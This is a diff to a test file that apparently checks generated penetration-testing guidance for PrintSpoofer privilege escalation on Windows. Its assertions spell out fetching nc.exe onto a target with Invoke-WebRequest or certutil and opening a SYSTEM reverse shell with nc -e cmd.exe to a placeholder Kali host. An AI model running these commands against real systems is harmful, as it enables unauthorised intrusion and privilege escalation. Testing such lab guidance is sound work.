@@ -385,6 +385,12 @@ test("restricted service accounts recover their default token before impersonati
   assert.match(impersonate.working, /<SYSTEM_PORT>.*differ from the current reverse-shell port/);
   assert.match(impersonate.working, /<NC_PATH>.*full target path.*supports `-e`/);
   assert.match(impersonate.working, /if exist "<NC_PATH>" \(echo FOUND\)/);
+  assert.match(impersonate.working, /\/usr\/share\/windows-resources\/binaries\/nc\.exe/);
+  assert.match(impersonate.working, /sudo apt install windows-binaries/);
+  assert.match(impersonate.working, /cp \/usr\/share\/windows-resources\/binaries\/nc\.exe ~\/printspoofer-transfer\/nc\.exe/);
+  assert.match(impersonate.working, /Invoke-WebRequest.*\/nc\.exe.*-OutFile '<NC_PATH>'/);
+  assert.match(impersonate.working, /certutil\.exe -urlcache -split -f.*\/nc\.exe.*<NC_PATH>/);
+  assert.match(impersonate.working, /target SHA-256 exactly matches the Kali value/);
   assert.match(impersonate.working, /rlwrap nc -lvnp <SYSTEM_PORT>/);
   assert.match(impersonate.working, /"<PRINTSPOOFER_PATH>" -c "<NC_PATH> <KALI_IP> <SYSTEM_PORT> -e cmd\.exe"/);
   assert.match(impersonate.working, /Separate callback reports SYSTEM.*\*\*WIN-01\*\*/);
